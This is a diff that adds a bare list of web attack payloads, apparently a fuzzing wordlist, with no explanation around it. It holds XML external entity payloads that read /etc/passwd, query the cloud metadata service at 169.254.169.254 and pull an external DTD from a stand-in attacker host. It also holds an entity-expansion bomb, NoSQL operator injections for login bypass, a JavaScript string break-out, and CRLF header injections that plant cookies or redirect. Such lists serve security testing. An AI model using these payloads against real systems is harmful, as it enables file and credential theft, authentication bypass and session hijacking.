@@ -1,0 +1,20 @@
+<?xml version="1.0"?><!DOCTYPE foo [<!ENTITY xxe SYSTEM "file:///etc/passwd">]><foo>&xxe;</foo>
+<?xml version="1.0"?><!DOCTYPE foo [<!ENTITY xxe SYSTEM "http://169.254.169.254/latest/meta-data/">]><foo>&xxe;</foo>
+<?xml version="1.0"?><!DOCTYPE foo [<!ENTITY % ext SYSTEM "http://evil.example/evil.dtd"> %ext;]><foo>x</foo>
+<?xml version="1.0"?><!DOCTYPE foo [<!ENTITY xxe SYSTEM "php://filter/convert.base64-encode/resource=/etc/passwd">]><foo>&xxe;</foo>
+<!DOCTYPE lolz [<!ENTITY lol "lol"><!ENTITY lol2 "&lol;&lol;&lol;&lol;&lol;">]><lolz>&lol2;</lolz>
+<?xml version="1.0"?><!DOCTYPE foo SYSTEM "file:///dev/random"><foo>x</foo>
+{"$ne":null}
+{"$ne":""}
+{"$gt":""}
+{"username":{"$ne":null},"password":{"$ne":null}}
+{"$where":"this.password==this.username"}
+{"$regex":"^admin"}
+{"$gt":"","$lt":"~"}
+{"id":{"$in":[1,2,3]}}
+';return true;var foo='
+%0d%0aSet-Cookie:sessid=hijacked
+%0d%0aLocation:http://evil.example
+foo%0d%0aContent-Length:0%0d%0a%0d%0aHTTP/1.1 200 OK
+test%0d%0aX-Injected:header
+%0aSet-Cookie:admin=true
